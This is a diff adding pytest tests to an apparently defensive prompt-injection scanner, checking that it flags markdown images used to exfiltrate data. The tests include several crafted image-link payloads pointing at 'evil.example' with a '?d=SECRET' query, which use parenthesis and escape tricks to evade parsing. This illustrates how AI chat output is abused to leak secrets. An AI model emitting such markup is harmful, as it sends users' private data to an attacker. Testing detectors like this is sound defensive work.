@@ -1501,3 +1501,53 @@ def test_bracket_heavy_text_does_not_stall_the_exfil_signal():
     for text in ("![" * 50_000, "![ [" * 40_000, "![x]" * 40_000, "[r]: " * 40_000, "\n[" * 80_000):
         scanner.scan(text)
     assert time.perf_counter() - start < 2.0
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        # CommonMark reads balanced parentheses and "](" as part of the destination, so each
+        # renders as one image URL that still carries the query.
+        "![a](https://evil.example/(x)?d=SECRET)",
+        "![a](https://evil.example/](x)?d=SECRET)",
+        "![a](https://evil.example/((x))?d=SECRET)",
+        "![a](https://evil.example/(x?d=SECRET))",
+        "![a](https://evil.example/\\)?d=SECRET)",
+        "![a](<https://evil.example/)?d=SECRET>)",
+        "![a](https://evil.example/![b](https://cdn.example/x)?d=SECRET)",
+    ],
+)
+def test_parentheses_in_an_image_url_do_not_hide_its_query(markup):
+    result = InjectionScanner().scan(markup)
+    assert "exfil_markdown" in result.signals and result.flagged
+
+
+@pytest.mark.parametrize(
+    "markup",
+    [
+        "[docs](https://en.example/wiki/Foo_(bar)?q=x)",
+        "![logo](https://cdn.example/Foo_(bar).png)",
+        "[![CI](https://cdn.example/badge.svg)](https://ci.example/build?branch=main)",
+        "![logo](https://cdn.example/logo.png) Did it work? Yes & no.",
+    ],
+)
+def test_parentheses_in_plain_links_and_query_free_images_are_not_exfiltration(markup):
+    assert "exfil_markdown" not in InjectionScanner().scan(markup).signals
+
+
+def test_parenthesis_heavy_image_urls_do_not_stall_the_exfil_signal():
+    scanner = InjectionScanner()
+    texts = (
+        "](" * 100_000,
+        "(" * 200_000,
+        "![a](https://x" * 14_000,
+        "![a](https://x)" * 13_000,
+        "![a](https://(x" * 13_000,
+        "![a](https://" + "(" * 8 + "x" * 200_000,
+        "![a](https://" + "(x)" * 66_000,
+        "![a](https://" + "\\(" * 100_000,
+    )
+    for text in texts:
+        start = time.perf_counter()
+        scanner.scan(text)
+        assert time.perf_counter() - start < 1.0, text[:40]
